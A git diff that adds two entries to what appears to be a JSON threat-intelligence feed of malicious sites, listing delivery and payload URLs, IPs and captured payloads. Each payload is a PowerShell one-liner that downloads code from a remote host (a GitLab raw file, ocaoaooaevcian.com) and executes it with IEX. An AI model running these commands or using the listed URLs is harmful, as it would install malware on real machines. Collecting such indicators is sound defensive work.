@@ -1202,5 +1202,53 @@
     ],
     "ReportId": "cmx5jiu8x09870omlfih20nak",
     "ScannedAt": "2026-12-02T03:02:29.586000+00:00"
+  },
+  {
+    "UrlDomain": "lovefoundation.org",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "66.235.200.145"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx5meblz09x10omlz6fbres8",
+    "ScannedAt": "2026-12-02T04:22:57.679000+00:00"
+  },
+  {
+    "UrlDomain": "socasualinc.com",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "160.153.0.118"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx5luhdq09vn0omlx41u0p3g",
+    "ScannedAt": "2026-12-02T04:07:32.041000+00:00"
   }
 ]
